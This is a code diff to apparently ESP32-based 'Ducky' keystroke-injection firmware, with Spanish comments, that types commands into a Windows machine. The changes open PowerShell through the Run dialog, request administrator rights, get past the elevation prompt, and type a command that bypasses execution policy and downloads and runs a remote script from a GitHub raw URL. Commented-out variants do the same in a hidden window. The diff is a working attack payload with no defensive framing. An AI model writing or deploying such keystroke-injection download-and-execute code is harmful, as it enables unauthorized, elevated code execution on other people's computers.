@@ -130,7 +130,7 @@ namespace Ducky {
         snprintf(digits, sizeof(digits), "%u", code);
 
         Keyboard.press(KEY_LEFT_ALT);
-        delay(10);
+        delay(8);
 
         for (uint8_t i = 0; digits[i] != '\0'; i++) {
             uint8_t key = keyboardNumpadKey(digits[i]);
@@ -140,13 +140,13 @@ namespace Ducky {
             }
 
             Keyboard.press(key);
-            delay(5);
+            delay(2);
             Keyboard.release(key);
-            delay(5);
+            delay(2);
         }
 
         Keyboard.release(KEY_LEFT_ALT);
-        delay(10);
+        delay(8);
     }
 
     // Escribe texto carácter por carácter, usando códigos Alt cuando hace falta.
@@ -178,11 +178,10 @@ namespace Ducky {
 
         // Abrir Ejecutar (Windows + r)
         keyboardWin('r');
-        delay(500);
+        delay(750);
 
         // Escribir CMD
-        keyboardText("cmd");
-        delay(50);
+        keyboardText("powershell");
 
         // Solicitar CMD como administrador (Ctrl + Shift + Enter)
         keyboardShortcut(KEY_LEFT_CTRL, KEY_LEFT_SHIFT, KEY_RETURN);
@@ -190,12 +189,15 @@ namespace Ducky {
 
         keyboardArrowLeft();
         keyboardKey(KEY_RETURN);
-        delay(2000);
+        delay(3000);
 
         keyboardType(
-            //"powershell -NoProfile -Command \"Start-Process powershell -ArgumentList '-NoExit','-Command','Set-ExecutionPolicy Bypass -Scope Process -Force; irm https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1 | iex' -WindowStyle Hidden\" & exit"
-            "powershell -NoProfile -Command \"Start-Process powershell -ArgumentList '-NoExit','-Command','Set-ExecutionPolicy Bypass -Scope Process -Force; irm https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1 | iex' -WindowStyle Hidden\""
+            "Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex; exit"
         );
+        /*keyboardType("start \"\" powershell -WindowStyle Hidden -NoProfile -Command \"");
+        keyboardType("Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex");
+        keyboardType("\" ");
+        //keyboardType("\" && exit");*/
         keyboardKey(KEY_RETURN);
         delay(500);
 
